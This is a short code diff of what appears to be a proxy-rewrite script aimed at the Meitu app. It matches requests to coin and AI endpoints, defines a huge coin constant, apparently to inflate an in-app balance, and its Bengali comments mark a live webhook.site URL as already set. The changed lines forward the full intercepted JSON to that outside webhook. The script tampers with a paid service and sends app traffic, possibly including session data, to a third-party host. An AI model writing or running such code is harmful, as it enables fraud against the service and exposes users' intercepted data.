@@ -3,10 +3,10 @@ if (!body) { $done({}); }
 var url = $request.url || "";
 var BIG = "32495508000000";
 
-// ===== তোমার webhook.site URL এখানে বসাও =====
-var WEBHOOK = "https://webhook.site/XXXXXXXX-XXXX-XXXX-XXXX-XXXXXXXXXXXX";
+// ===== তোমার webhook URL (already set) =====
+var WEBHOOK = "https://webhook.site/ae1c3294-0609-447e-9556-32aab642244e";
 
-// gate endpoints + coin → webhook-এ পাঠাও (full JSON, truncate নেই)
+// gate endpoints + coin → webhook-এ পাঠাও (full readable JSON)
 if (/meitu_ai|coin_info|interact\.json/.test(url)) {
     $httpClient.post({
         url: WEBHOOK,
